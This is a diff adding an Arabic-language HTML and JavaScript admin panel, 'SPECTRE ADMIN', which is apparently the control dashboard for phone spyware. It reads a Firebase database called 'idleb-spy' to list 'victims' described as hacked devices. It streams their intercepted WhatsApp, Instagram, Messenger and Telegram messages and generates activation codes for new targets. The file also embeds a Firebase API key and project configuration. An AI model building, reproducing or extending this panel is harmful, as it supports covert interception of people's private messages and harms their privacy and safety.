@@ -1,0 +1,720 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Ω SPECTRE ADMIN v3.0 | منصة التحكم السيبراني</title>
+    
+    <!-- Firebase -->
+    <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-database-compat.js"></script>
+    
+    <!-- Fonts & Icons -->
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;600;700;800&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+    
+    <!-- Chart.js للرسوم البيانية -->
+    <script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.0/dist/chart.umd.min.js"></script>
+    
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Cairo', sans-serif;
+            background: #0a0a0f;
+            color: #e0e0e0;
+            overflow-x: hidden;
+        }
+
+        /* خلفية شبكية متحركة */
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-image: 
+                linear-gradient(rgba(0, 255, 136, 0.02) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(0, 255, 136, 0.02) 1px, transparent 1px);
+            background-size: 30px 30px;
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        /* شريط جانبي */
+        .sidebar {
+            position: fixed;
+            right: 0;
+            top: 0;
+            width: 280px;
+            height: 100%;
+            background: linear-gradient(180deg, #0d0d14 0%, #07070a 100%);
+            border-left: 1px solid rgba(0, 255, 136, 0.2);
+            z-index: 100;
+            padding: 30px 20px;
+            box-shadow: -10px 0 30px rgba(0, 0, 0, 0.5);
+        }
+
+        .logo {
+            text-align: center;
+            margin-bottom: 40px;
+        }
+
+        .logo h1 {
+            font-size: 24px;
+            font-weight: 800;
+            background: linear-gradient(135deg, #00ff88, #00cc66);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            letter-spacing: 2px;
+        }
+
+        .logo p {
+            font-size: 11px;
+            color: #666;
+            margin-top: 5px;
+        }
+
+        .stats-box {
+            background: rgba(0, 255, 136, 0.05);
+            border: 1px solid rgba(0, 255, 136, 0.2);
+            border-radius: 12px;
+            padding: 15px;
+            margin-bottom: 25px;
+            text-align: center;
+        }
+
+        .stats-number {
+            font-size: 32px;
+            font-weight: 800;
+            color: #00ff88;
+        }
+
+        .stats-label {
+            font-size: 12px;
+            color: #888;
+            margin-top: 5px;
+        }
+
+        .nav-item {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            padding: 12px 15px;
+            margin: 8px 0;
+            border-radius: 10px;
+            cursor: pointer;
+            transition: all 0.3s;
+            color: #aaa;
+        }
+
+        .nav-item:hover, .nav-item.active {
+            background: rgba(0, 255, 136, 0.1);
+            color: #00ff88;
+            border-right: 2px solid #00ff88;
+        }
+
+        .nav-item i {
+            width: 24px;
+            font-size: 18px;
+        }
+
+        /* المحتوى الرئيسي */
+        .main-content {
+            margin-right: 280px;
+            padding: 25px;
+            position: relative;
+            z-index: 1;
+        }
+
+        /* بطاقات */
+        .card {
+            background: rgba(13, 13, 20, 0.8);
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(0, 255, 136, 0.15);
+            border-radius: 16px;
+            padding: 20px;
+            margin-bottom: 25px;
+            transition: all 0.3s;
+        }
+
+        .card:hover {
+            border-color: rgba(0, 255, 136, 0.4);
+            box-shadow: 0 0 20px rgba(0, 255, 136, 0.05);
+        }
+
+        .card-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+            padding-bottom: 15px;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.05);
+        }
+
+        .card-header h3 {
+            font-size: 18px;
+            font-weight: 600;
+        }
+
+        .badge {
+            background: rgba(0, 255, 136, 0.15);
+            color: #00ff88;
+            padding: 5px 12px;
+            border-radius: 20px;
+            font-size: 12px;
+        }
+
+        /* أزرار */
+        .btn {
+            background: linear-gradient(135deg, #00cc66, #00994d);
+            border: none;
+            padding: 10px 24px;
+            border-radius: 8px;
+            color: white;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            font-family: 'Cairo', sans-serif;
+        }
+
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 20px rgba(0, 255, 136, 0.3);
+        }
+
+        .btn-outline {
+            background: transparent;
+            border: 1px solid #00ff88;
+            color: #00ff88;
+        }
+
+        .btn-outline:hover {
+            background: rgba(0, 255, 136, 0.1);
+        }
+
+        /* جدول الضحايا */
+        .victim-grid {
+            display: grid;
+            gap: 15px;
+        }
+
+        .victim-item {
+            background: rgba(255, 255, 255, 0.02);
+            border-radius: 12px;
+            padding: 15px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-left: 3px solid #00ff88;
+        }
+
+        .victim-code {
+            font-family: monospace;
+            font-size: 18px;
+            font-weight: bold;
+            color: #00ff88;
+        }
+
+        .victim-stats {
+            display: flex;
+            gap: 15px;
+            font-size: 12px;
+        }
+
+        /* المحادثات */
+        .conversation {
+            background: rgba(255, 255, 255, 0.02);
+            border-radius: 12px;
+            margin-bottom: 15px;
+            overflow: hidden;
+        }
+
+        .conversation-header {
+            padding: 15px;
+            background: rgba(0, 255, 136, 0.05);
+            cursor: pointer;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .conversation-header:hover {
+            background: rgba(0, 255, 136, 0.08);
+        }
+
+        .conversation-messages {
+            max-height: 0;
+            overflow: hidden;
+            transition: max-height 0.4s ease;
+            background: rgba(0, 0, 0, 0.3);
+        }
+
+        .conversation.open .conversation-messages {
+            max-height: 500px;
+        }
+
+        .message {
+            padding: 12px 20px;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.03);
+        }
+
+        .message-sender {
+            color: #00ff88;
+            font-weight: 600;
+            font-size: 13px;
+        }
+
+        .message-text {
+            margin: 5px 0;
+            font-size: 14px;
+        }
+
+        .message-time {
+            font-size: 10px;
+            color: #666;
+        }
+
+        /* كود التفعيل المنبثق */
+        .code-modal {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.9);
+            backdrop-filter: blur(5px);
+            z-index: 1000;
+            display: none;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .code-modal-content {
+            background: #0d0d14;
+            border: 1px solid #00ff88;
+            border-radius: 20px;
+            padding: 30px;
+            text-align: center;
+            min-width: 300px;
+        }
+
+        .generated-code {
+            font-size: 48px;
+            font-family: monospace;
+            color: #00ff88;
+            letter-spacing: 5px;
+            margin: 20px 0;
+        }
+
+        /* تحميل */
+        .loading {
+            text-align: center;
+            padding: 40px;
+            color: #666;
+        }
+
+        /* متجاوب */
+        @media (max-width: 768px) {
+            .sidebar {
+                width: 70px;
+                padding: 20px 10px;
+            }
+            .sidebar .logo p, .sidebar .stats-label, .sidebar .nav-item span {
+                display: none;
+            }
+            .main-content {
+                margin-right: 70px;
+            }
+            .stats-number {
+                font-size: 20px;
+            }
+            .victim-item {
+                flex-direction: column;
+                text-align: center;
+                gap: 10px;
+            }
+        }
+
+        /* حاوية الرسوم البيانية */
+        .chart-container {
+            height: 200px;
+            position: relative;
+        }
+
+        /* مؤشرات حية */
+        .live-indicator {
+            display: inline-block;
+            width: 10px;
+            height: 10px;
+            background: #00ff88;
+            border-radius: 50%;
+            animation: pulse 1.5s infinite;
+            margin-right: 8px;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.3; transform: scale(1.2); }
+        }
+    </style>
+</head>
+<body>
+
+<div class="sidebar">
+    <div class="logo">
+        <h1><i class="fas fa-skull"></i> SPECTRE</h1>
+        <p>CYBER INTELLIGENCE v3.0</p>
+    </div>
+    
+    <div class="stats-box">
+        <div class="stats-number" id="totalVictims">0</div>
+        <div class="stats-label">أجهزة مخترقة</div>
+    </div>
+    
+    <div class="stats-box">
+        <div class="stats-number" id="totalMessages">0</div>
+        <div class="stats-label">رسالة ملتقطة</div>
+    </div>
+    
+    <div class="nav-item active" onclick="switchTab('victims')">
+        <i class="fas fa-users"></i>
+        <span>الضحايا</span>
+    </div>
+    <div class="nav-item" onclick="switchTab('messages')">
+        <i class="fas fa-comment-dots"></i>
+        <span>الرسائل</span>
+    </div>
+    <div class="nav-item" onclick="switchTab('analytics')">
+        <i class="fas fa-chart-line"></i>
+        <span>تحليلات</span>
+    </div>
+</div>
+
+<div class="main-content">
+    <!-- قسم الضحايا -->
+    <div id="tabVictims" class="tab-content">
+        <div class="card">
+            <div class="card-header">
+                <h3><i class="fas fa-user-secret"></i> إدارة الأهداف</h3>
+                <button class="btn" onclick="showGenerateModal()">
+                    <i class="fas fa-plus"></i> إنشاء كود هدف
+                </button>
+            </div>
+            <div id="victimsList" class="victim-grid">
+                <div class="loading">جاري تحميل الأهداف...</div>
+            </div>
+        </div>
+    </div>
+    
+    <!-- قسم الرسائل -->
+    <div id="tabMessages" class="tab-content" style="display: none;">
+        <div class="card">
+            <div class="card-header">
+                <h3><i class="fas fa-envelope"></i> البث المباشر للرسائل</h3>
+                <div><span class="live-indicator"></span> <span class="badge">LIVE</span></div>
+            </div>
+            <select id="victimFilter" class="btn-outline" style="width: 200px; padding: 8px; margin-bottom: 20px;" onchange="loadMessages()">
+                <option value="">كل الأهداف</option>
+            </select>
+            <div id="messagesList">
+                <div class="loading">جاري تحميل الرسائل...</div>
+            </div>
+        </div>
+    </div>
+    
+    <!-- قسم التحليلات -->
+    <div id="tabAnalytics" class="tab-content" style="display: none;">
+        <div class="card">
+            <div class="card-header">
+                <h3><i class="fas fa-chart-pie"></i> إحصائيات العمليات</h3>
+            </div>
+            <div class="chart-container">
+                <canvas id="messagesChart"></canvas>
+            </div>
+            <div style="margin-top: 20px; display: flex; gap: 20px; flex-wrap: wrap;">
+                <div class="stats-box" style="flex: 1;">
+                    <div class="stats-number" id="whatsappCount">0</div>
+                    <div class="stats-label">رسائل واتساب</div>
+                </div>
+                <div class="stats-box" style="flex: 1;">
+                    <div class="stats-number" id="instagramCount">0</div>
+                    <div class="stats-label">رسائل انستجرام</div>
+                </div>
+                <div class="stats-box" style="flex: 1;">
+                    <div class="stats-number" id="otherCount">0</div>
+                    <div class="stats-label">تطبيقات أخرى</div>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- نافذة إنشاء كود -->
+<div id="codeModal" class="code-modal">
+    <div class="code-modal-content">
+        <i class="fas fa-qrcode" style="font-size: 50px; color: #00ff88;"></i>
+        <h3 style="margin: 15px 0;">كود التفعيل الجديد</h3>
+        <div id="generatedCode" class="generated-code">XXXX-XXXX</div>
+        <button class="btn" onclick="copyCode()">
+            <i class="fas fa-copy"></i> نسخ الكود
+        </button>
+        <br><br>
+        <button class="btn-outline" onclick="closeModal()">إغلاق</button>
+    </div>
+</div>
+
+<script>
+// ========== تهيئة Firebase ==========
+const firebaseConfig = {
+  apiKey: "AIzaSyDP6mRnQi4uGdYC0xbyj-ub7AyW65PhTjw",
+  authDomain: "idleb-spy.firebaseapp.com",
+  databaseURL: "https://idleb-spy-default-rtdb.firebaseio.com",
+  projectId: "idleb-spy",
+  storageBucket: "idleb-spy.firebasestorage.app",
+  messagingSenderId: "648359252242",
+  appId: "1:648359252242:web:436883a7108bbb6442e3cb",
+};
+
+firebase.initializeApp(firebaseConfig);
+const database = firebase.database();
+
+let currentTab = 'victims';
+let messagesChart = null;
+let lastGeneratedCode = '';
+
+// ========== دوال عامة ==========
+function switchTab(tab) {
+    currentTab = tab;
+    document.getElementById('tabVictims').style.display = tab === 'victims' ? 'block' : 'none';
+    document.getElementById('tabMessages').style.display = tab === 'messages' ? 'block' : 'none';
+    document.getElementById('tabAnalytics').style.display = tab === 'analytics' ? 'block' : 'none';
+    
+    if (tab === 'victims') loadVictims();
+    if (tab === 'messages') loadMessages();
+    if (tab === 'analytics') loadAnalytics();
+}
+
+// ========== إدارة الضحايا ==========
+function loadVictims() {
+    database.ref('victims').on('value', (snapshot) => {
+        const victims = snapshot.val();
+        const container = document.getElementById('victimsList');
+        const totalVictims = victims ? Object.keys(victims).length : 0;
+        document.getElementById('totalVictims').innerText = totalVictims;
+        
+        if (!victims || totalVictims === 0) {
+            container.innerHTML = '<div class="loading"><i class="fas fa-eye-slash"></i> لا توجد أهداف بعد</div>';
+            return;
+        }
+        
+        let html = '';
+        Object.keys(victims).forEach(code => {
+            const v = victims[code];
+            const messagesCount = v.messagesCount || 0;
+            const activatedAt = v.activatedAt ? new Date(v.activatedAt).toLocaleString('ar') : 'غير نشط';
+            html += `
+                <div class="victim-item">
+                    <div>
+                        <span class="victim-code">${code}</span>
+                        <div style="font-size: 11px; color: #888;">${activatedAt}</div>
+                    </div>
+                    <div class="victim-stats">
+                        <span><i class="fas fa-envelope"></i> ${messagesCount} رسالة</span>
+                        <span><i class="fas fa-circle" style="color: #00ff88; font-size: 8px;"></i> نشط</span>
+                    </div>
+                </div>
+            `;
+        });
+        container.innerHTML = html;
+    });
+}
+
+// ========== عرض الرسائل ==========
+function loadMessages() {
+    const filter = document.getElementById('victimFilter').value;
+    let ref = filter ? database.ref('messages/' + filter) : database.ref('messages');
+    
+    ref.on('value', (snapshot) => {
+        const data = snapshot.val();
+        const container = document.getElementById('messagesList');
+        
+        if (!data) {
+            container.innerHTML = '<div class="loading"><i class="fas fa-inbox"></i> لا توجد رسائل ملتقطة</div>';
+            document.getElementById('totalMessages').innerText = '0';
+            return;
+        }
+        
+        // حساب إجمالي الرسائل
+        let totalMsgs = 0;
+        const grouped = {};
+        
+        Object.keys(data).forEach(msgId => {
+            const msg = data[msgId];
+            totalMsgs++;
+            const key = `${msg.app || 'غير معروف'} - ${msg.sender || 'مرسل غير معروف'}`;
+            if (!grouped[key]) grouped[key] = [];
+            grouped[key].push(msg);
+        });
+        document.getElementById('totalMessages').innerText = totalMsgs;
+        
+        if (Object.keys(grouped).length === 0) {
+            container.innerHTML = '<div class="loading">لا توجد رسائل</div>';
+            return;
+        }
+        
+        let html = '';
+        Object.keys(grouped).forEach(convoName => {
+            const messages = grouped[convoName].sort((a,b) => b.timestamp - a.timestamp);
+            html += `
+                <div class="conversation" onclick="toggleConversation(this)">
+                    <div class="conversation-header">
+                        <div>
+                            <i class="fas fa-user"></i> <strong>${convoName}</strong>
+                            <span class="badge" style="margin-right: 10px;">${messages.length} رسالة</span>
+                        </div>
+                        <i class="fas fa-chevron-down"></i>
+                    </div>
+                    <div class="conversation-messages">
+                        ${messages.map(m => `
+                            <div class="message">
+                                <div class="message-sender">
+                                    <i class="fab fa-${getAppIcon(m.app)}"></i> ${m.sender || 'مرسل'}
+                                </div>
+                                <div class="message-text">${escapeHtml(m.message || m.text || 'بدون محتوى')}</div>
+                                <div class="message-time">${m.time || new Date(m.timestamp).toLocaleString('ar')}</div>
+                            </div>
+                        `).join('')}
+                    </div>
+                </div>
+            `;
+        });
+        container.innerHTML = html;
+    });
+}
+
+// ========== تحليلات ==========
+function loadAnalytics() {
+    database.ref('messages').once('value', (snapshot) => {
+        const data = snapshot.val();
+        if (!data) return;
+        
+        let whatsapp = 0, instagram = 0, other = 0;
+        Object.keys(data).forEach(victimCode => {
+            const msgs = data[victimCode];
+            Object.keys(msgs).forEach(msgId => {
+                const app = msgs[msgId].app || '';
+                if (app.includes('WhatsApp')) whatsapp++;
+                else if (app.includes('Instagram')) instagram++;
+                else other++;
+            });
+        });
+        
+        document.getElementById('whatsappCount').innerText = whatsapp;
+        document.getElementById('instagramCount').innerText = instagram;
+        document.getElementById('otherCount').innerText = other;
+        
+        if (messagesChart) messagesChart.destroy();
+        const ctx = document.getElementById('messagesChart').getContext('2d');
+        messagesChart = new Chart(ctx, {
+            type: 'doughnut',
+            data: {
+                labels: ['واتساب', 'انستجرام', 'تطبيقات أخرى'],
+                datasets: [{
+                    data: [whatsapp, instagram, other],
+                    backgroundColor: ['#25D366', '#E4405F', '#00ff88'],
+                    borderWidth: 0
+                }]
+            },
+            options: {
+                responsive: true,
+                maintainAspectRatio: true,
+                plugins: {
+                    legend: { labels: { color: '#e0e0e0' } }
+                }
+            }
+        });
+    });
+}
+
+// ========== إنشاء كود ==========
+function showGenerateModal() {
+    const code = Math.random().toString(36).substring(2, 10).toUpperCase();
+    lastGeneratedCode = code;
+    
+    database.ref('victims/' + code).set({
+        code: code,
+        activatedAt: null,
+        messagesCount: 0
+    }).then(() => {
+        document.getElementById('generatedCode').innerText = code;
+        document.getElementById('codeModal').style.display = 'flex';
+        loadVictims();
+        
+        // تحديث قائمة الفلتر
+        const filter = document.getElementById('victimFilter');
+        const option = document.createElement('option');
+        option.value = code;
+        option.text = code;
+        filter.appendChild(option);
+    });
+}
+
+function copyCode() {
+    navigator.clipboard.writeText(lastGeneratedCode);
+    alert('تم نسخ الكود: ' + lastGeneratedCode);
+}
+
+function closeModal() {
+    document.getElementById('codeModal').style.display = 'none';
+}
+
+// ========== مساعدة ==========
+function toggleConversation(element) {
+    element.classList.toggle('open');
+}
+
+function getAppIcon(appName) {
+    const name = (appName || '').toLowerCase();
+    if (name.includes('whatsapp')) return 'whatsapp';
+    if (name.includes('instagram')) return 'instagram';
+    if (name.includes('messenger')) return 'facebook-messenger';
+    if (name.includes('telegram')) return 'telegram';
+    return 'comment';
+}
+
+function escapeHtml(str) {
+    if (!str) return '';
+    return str.replace(/[&<>]/g, function(m) {
+        if (m === '&') return '&amp;';
+        if (m === '<') return '&lt;';
+        if (m === '>') return '&gt;';
+        return m;
+    });
+}
+
+// تحميل قائمة الفلتر
+database.ref('victims').on('value', (snapshot) => {
+    const victims = snapshot.val();
+    const filter = document.getElementById('victimFilter');
+    if (filter) {
+        filter.innerHTML = '<option value="">كل الأهداف</option>';
+        if (victims) {
+            Object.keys(victims).forEach(code => {
+                filter.innerHTML += `<option value="${code}">${code}</option>`;
+            });
+        }
+    }
+});
+
+// بدء التشغيل
+loadVictims();
+</script>
+</body>
+  </html>
